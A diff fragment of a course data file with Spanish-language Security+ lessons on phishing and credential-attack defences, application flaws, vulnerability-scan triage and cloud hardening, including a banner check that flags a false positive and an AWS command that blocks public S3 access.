+          "Cada ataque social fabrica confianza más urgencia: los detalles exactos de la reunión del consejo en el phishing, el ID de empleado recitado a soporte, el «departamento de fraude» exigiendo transferencia instantánea. La defensa siempre es el mismo movimiento — terminar el contacto y restablecerlo por canal que el atacante no controle.",
+          "Hechos públicos no son autenticación: nombres, ID y nombres de gerentes de LinkedIn hacen convincente el pretexto pero no prueban nada. La verificación de soporte debe apoyarse en secretos o devoluciones de llamada a números en archivo. Y algunas reglas deben ser absolutas: códigos MFA nunca se dicen en voz alta, a nadie, por ninguna razón.",
+          "Los gestores de contraseñas son detectores de phishing: negativa a autocompletar en dominio parecido es la señal. Enseña al personal que el silencio del gestor más una URL ligeramente mal es todo el veredicto — sin más investigación antes de cerrar la pestaña."
+        ],
+        "heading": "Confianza fabricada: verifica fuera de banda"
+      },
+      {
+        "body": [
+          "Password spraying queda bajo umbrales de bloqueo por diseño — pocos intentos por usuario en miles de usuarios. Bloqueos de cuenta no lo atraparán; MFA más limitación conductual sí. Y toda cuenta autenticada durante la ventana de spraying se trata como comprometida.",
+          "Mensajes de error distintos («usuario no encontrado» contra «contraseña incorrecta») son oráculos de enumeración de cuentas que alimentan phishing dirigido. El patrón seguro es respuestas ambiguas («si existe una cuenta, le enviamos correo») más limitación — servicial a usuarios, inútil a atacantes.",
+          "Credential stuffing usa contraseñas reales de otras brechas: la defensa es MFA más monitoreo de corpus de brechas, porque las contraseñas son correctas y los bloqueos no salvarán credenciales reutilizadas."
+        ],
+        "heading": "Ataques a credenciales: más allá de bloqueos"
+      },
+      {
+        "body": [
+          "Inyección es falla de frontera código/datos: SQL concatenado, entrada reflejada, contenido de ticket sin escapar. Correcciones estructurales son consultas parametrizadas y codificación de salida — listas negras y escape son saltables. Los WAF son reductores de velocidad, no correcciones.",
+          "Fallas de autorización (IDOR, revisiones de función faltantes) son los incidentes «conectado pero mirando datos ajenos» más comunes: cada recuperación de objeto debe verificar propiedad del lado servidor. Nunca confíes en el parámetro, el campo oculto o el cliente.",
+          "Acciones que cambian estado deben ser POST con tokens anti-CSRF, subidas validadas por contenido y guardadas fuera de raíz web, y parsers XML no deben resolver entidades externas. Cada una es falla de valores seguros por defecto — la corrección hace la conducta segura el defecto, no decisión caso por caso."
+        ],
+        "heading": "Fallas de aplicación como incidentes"
+      }
+    ],
+    "overview": [
+      "El humano y la aplicación son los dos blancos más blandos, y los atacantes trabajan ambos. Los escenarios de esta lección son los juicios que los defensores realmente hacen: un correo perfectamente personalizado a la directora financiera, una llamada a soporte armada con hechos de LinkedIn, un formulario de inicio que responde «usuario no encontrado» un poco demasiado servicialmente, un cupón que se aplica dos veces con doble clic. Cada uno empareja la técnica social con el control técnico que la derrota.",
+      "Esta lección cubre variantes de phishing (spear, whaling, vishing, smishing, quishing), pretexto y verificación en soporte, ataques a credenciales (spraying, stuffing, enumeración) y las fallas de aplicación clase OWASP como escenarios de incidente — inyección, XSS, IDOR, XXE, SSRF, condiciones de carrera y subidas inseguras — con las correcciones estructurales de cada una."
+    ]
+  },
+  "secplus-vuln-scenarios": {
+    "cheatSheet": [
+      [
+        "Hallazgos de banner",
+        "Verificar con escaneo con credenciales"
+      ],
+      [
+        "Credenciales de escaneo muertas",
+        "Resultados inválidos: corregir credenciales, re-correr"
+      ],
+      [
+        "CVSS contra riesgo",
+        "Severidad ≠ exposición; KEV desempata"
+      ],
+      [
+        "Zero-day",
+        "Controles compensatorios ahora, parche al salir"
+      ],
+      [
+        "Sin parche",
+        "Segmento + lista blanca + excepción fechada"
+      ],
+      [
+        "Shadow IT",
+        "Cuarentena, identificar, incorporar o retirar"
+      ],
+      [
+        "Divulgación",
+        "Acusar recibo, validar, corregir, acreditar"
+      ],
+      [
+        "Aceptación de riesgo",
+        "Escrita, firmada, limitada en tiempo"
+      ],
+      [
+        "DNS colgante",
+        "Borrar registros muertos; auditar continuamente"
+      ],
+      [
+        "Secretos codificados",
+        "Rotar + auditar uso + escaneo CI"
+      ],
+      [
+        "Bucket público + GET",
+        "Exposición + acceso = brecha"
+      ],
+      [
+        "Métricas de vulnerabilidades",
+        "MTTR de críticos expuestos, envejecimiento"
+      ]
+    ],
+    "examples": [
+      {
+        "code": "Escáner: 'Apache 2.4.49 path traversal (CVE-2021-41773)' en 10.0.3.7\nRevisar: curl -sI http://10.0.3.7 | grep Server\n         Server: nginx/1.24.0\nResultado: falso positivo (producto equivocado); documentar y ajustar el plug-in",
+        "explanation": "Verifica antes de escalar. Registrar falsos positivos y por qué detiene que el mismo hallazgo consuma tiempo cada mes.",
+        "title": "Validar un hallazgo del escáner"
+      }
+    ],
+    "further_reading": [
+      {
+        "title": "National Vulnerability Database",
+        "url": "https://nvd.nist.gov/"
+      },
+      {
+        "title": "FIRST — Common Vulnerability Scoring System",
+        "url": "https://www.first.org/cvss/"
+      },
+      {
+        "title": "FIRST — Exploit Prediction Scoring System (EPSS)",
+        "url": "https://www.first.org/epss/"
+      }
+    ],
+    "learn": [
+      {
+        "body": [
+          "Escaneos no autenticados adivinan desde banners; con credenciales verifican desde gestores de paquetes. Tratar 4.000 coincidencias de banner como hallazgos quema el trimestre en fantasmas — verifica el método de detección antes de reabrir el trabajo. Y un escaneo cuyas credenciales vencieron a mitad es peor que ningún escaneo: reporta confianza que no tiene.",
+          "Plug-ins viejos marcan sistemas parcheados; detección de versión lee mal correcciones retroportadas. La disciplina es reproducir el hallazgo con datos actuales y con credenciales antes de programar el trabajo. Re-parchear un sistema parcheado es desperdicio puro.",
+          "El descubrimiento es parte del escaneo: 60 dispositivos desconocidos en un escaneo significa shadow IT, y activos desconocidos son activos sin parche. Cuarentena primero a una VLAN de descubrimiento, identifica dueños, luego incorpora o retira."
+        ],
+        "heading": "Los escaneos mienten: verifica antes de parchear"
+      },
+      {
+        "body": [
+          "CVSS mide la vulnerabilidad; el riesgo la mide en tu entorno. Un 7,5 expuesto a Internet con exploit público supera un 9,8 aislado — exposición más explotabilidad vence el número. Elementos en lista KEV y cercanía a joyas de la corona desempatan.",
+          "Zero-days invierten el orden: cuando no hay parche, controles compensatorios se vuelven el parche — restringir interfaces de gestión, desplegar firmas IPS, aumentar monitoreo — luego parchear la hora en que salga. Esperar al proveedor sin protección no es estrategia.",
+          "Sistemas sin parche (dispositivos médicos, equipo industrial en fin de vida) reciben trato estándar siempre: segmento dedicado, solo tráfico en lista blanca, monitoreo y excepción de riesgo documentada con fecha de revisión. «Lo reemplazaremos algún día» no es control."
+        ],
+        "heading": "Riesgo, no solo severidad"
+      },
+      {
+        "body": [
+          "Divulgación coordinada es contrato: acusa recibo pronto, valida, corrige dentro de la ventana, acredita al investigador. Ignorar a un reportero de buena fe convierte un aliado en divulgación completa — y pública. Trata reportes externos como pruebas de penetración gratis.",
+          "Aceptación de riesgo es decisión con papeles y vencimiento: escrita, firmada al nivel de autoridad correcto, con controles compensatorios y fecha de revisión. Ignorar en silencio no es aceptación — es negligencia con mejor marca.",
+          "Mide resultados, no actividad: tiempo medio de remediación de críticos expuestos, envejecimiento de excepciones, hallazgos repetidos. Cuando conteos de tickets cerrados se ven geniales mientras MTTR sube, el programa optimiza victorias fáciles — reancla el reporte a gerencia en métricas ponderadas por riesgo."
+        ],
+        "heading": "Divulgación, recompensas y medición honesta"
+      }
+    ],
+    "overview": [
+      "La gestión de vulnerabilidades es donde la seguridad se encuentra con el calendario: cada parche compite con disponibilidad, cada escaneo miente un poco y cada «crítico» necesita contexto. Los escenarios de esta lección son las decisiones que un ingeniero de seguridad realmente toma — cuál de 4.000 hallazgos es real, qué hacer cuando no hay parche, cómo responder a un investigador y cómo saber si el programa realmente funciona.",
+      "Esta lección cubre interpretación de escaneos (falsos positivos, con credenciales contra no autenticado, integridad del escaneo), priorización por riesgo (CVSS contra exposición contra explotabilidad, KEV), respuesta a zero-day y sistemas sin parche con controles compensatorios, divulgación coordinada y bug bounties, y las métricas que prueban que un programa de vulnerabilidades funciona."
+    ]
+  },
+  "secplus-cloud-scenarios": {
+    "cheatSheet": [
+      [
+        "Responsabilidad compartida",
+        "Proveedor: plataforma; tú: configuración, identidad, datos"
+      ],
+      [
+        "Causa de brecha cloud n.º 1",
+        "Mala configuración, no zero-days"
+      ],
+      [
+        "Deriva IaC",
+        "Reconciliar hotfixes en código"
+      ],
+      [
+        "IAM serverless",
+        "Privilegio mínimo por función"
+      ],
+      [
+        "Contenedores",
+        "No-root, base mínima, imágenes firmadas"
+      ],
+      [
+        "CI Kubernetes",
+        "Roles acotados a namespace, sin cluster-admin"
+      ],
+      [
+        "Servicio de metadatos",
+        "IMDSv2 (token) vence IMDSv1"
+      ],
+      [
+        "Cloud en la sombra",
+        "Sin registro, sin SSO = riesgo invisible"
+      ],
+      [
+        "Política de confianza *",
+        "Puerta abierta — acotar a principales nombrados"
+      ],
+      [
+        "Tercero entre cuentas",
+        "ID externo detiene confused deputy"
+      ],
+      [
+        "Copias",
+        "Cuenta separada + inmutabilidad Object Lock"
+      ],
+      [
+        "Residencia",
+        "Contratos deciden región, no latencia"
+      ]
+    ],
+    "examples": [
+      {
+        "code": "aws s3api put-public-access-block --bucket reports-prod \\\n  --public-access-block-configuration \\\n  BlockPublicAcls=true,IgnorePublicAcls=true,BlockPublicPolicy=true,RestrictPublicBuckets=true\naws s3api get-bucket-policy-status --bucket reports-prod\n  { \"PolicyStatus\": { \"IsPublic\": false } }",
+        "explanation": "Block Public Access supera ACL y políticas que expondrían el bucket. Buckets nuevos lo tienen por defecto; actívalo también a nivel de cuenta.",
+        "title": "Corregir un bucket S3 público"
+      }
+    ],
+    "further_reading": [
+      {
+        "title": "AWS Well-Architected Framework",
+        "url": "https://docs.aws.amazon.com/wellarchitected/latest/userguide/"
+      },
+      {
+        "title": "Microsoft Cloud Adoption Framework",
+        "url": "https://learn.microsoft.com/en-us/azure/cloud-adoption-framework/"
+      },
+      {
+        "title": "Cloud Security Alliance — Cloud Controls Matrix",
+        "url": "https://cloudsecurityalliance.org/research/cloud-controls-matrix"
+      }
+    ],
+    "learn": [
+      {
+        "body": [
+          "Responsabilidad compartida es frontera, no borrón: el proveedor asegura hipervisor, edificio y servicio gestionado — tú aseguras tus configuraciones, identidades, datos y código. Casi cada brecha cloud titular es mala configuración del lado del cliente: bucket público, grupo de seguridad abierto, clave cometida.",
+          "Guardarraíles vencen guía: SCP, políticas de organización y revisiones CI hacen el camino seguro el defecto. Confiar en que cada ingeniero recuerde cada ajuste es como ocurren 300 grupos de seguridad abiertos. Denegar por defecto y remediación automatizada convierten política en física.",
+          "Cloud en la sombra es enemiga del modelo: cargas en cuentas personales no tienen registro, SSO ni desaprovisionamiento. Tráelas bajo la organización o apágalas — infraestructura invisible es infraestructura desprotegida."
+        ],
+        "heading": "Tu mitad del modelo compartido"
+      },
+      {
+        "body": [
+          "Infraestructura como código solo funciona si el código es la verdad: hotfixes que saltan el pipeline se vuelven deriva permanente, y el próximo despliegue sorprende a todos. Reconcilia cada cambio en código, escanéalo antes de aplicar y trata la salida del plan como revisión de seguridad.",
+          "Contenedores y serverless intercambian servidores por cadenas de suministro: imágenes base mínimas, artefactos firmados, runtimes no-root y roles IAM por función. Efímero no significa invisible — escanea funciones como cualquier código y acota roles a las API exactas llamadas.",
+          "Kubernetes concentra privilegio: cluster-admin para un bot CI es toma permanente esperando token filtrado. Roles acotados a namespace, políticas de admisión e imágenes firmadas evitan que el orquestador se vuelva del atacante."
+        ],
+        "heading": "IaC, contenedores y disciplina efímera"
+      },
+      {
+        "body": [
+          "Identidad cloud es el nuevo perímetro: políticas de confianza comodín, usuarios IAM viejos y registro de auditoría desactivado son equivalentes cloud de puertas abiertas. Acota confianzas a principales nombrados, desaprovisiona en eventos de RR. HH. y nunca cortes registro para ahorrar dinero.",
+          "No puedes proteger lo que no puedes enumerar: multi-cloud sin inventario agregado y etiquetado consistente son tres puntos ciegos. Un CSPM o CMDB con etiquetado impuesto convierte dispersión en algo que realmente puedes defender.",
+          "Residencia de datos la deciden contratos y reguladores, no latencia: cuando el acuerdo dice UE, la elección de región es cumplimiento. El cifrado no supera la residencia — a la ley le importa dónde duermen los bits."
+        ],
+        "heading": "Identidad, visibilidad y residencia"
+      }
+    ],
+    "overview": [
+      "La seguridad en la nube es la disciplina de controlar lo que ya no posees: el proveedor posee el hipervisor y el edificio, tú posees todo lo que configuras — y la mala configuración es la causa de brecha número uno. Los escenarios de esta lección son las decisiones que los ingenieros cloud realmente toman — el bucket público con descargas anónimas, el estado Terraform desviado, la función serverless con rol admin, la región única que no es plan DR.",
+      "Esta lección cubre responsabilidad compartida en la práctica, disciplina IaC, endurecimiento de contenedores y Kubernetes, identidad en la nube, visibilidad multi-cloud y residencia de datos. Si los mazos de trivia te enseñaron el vocabulario, estos escenarios te enseñan los reflejos."
     ]
   }
 };
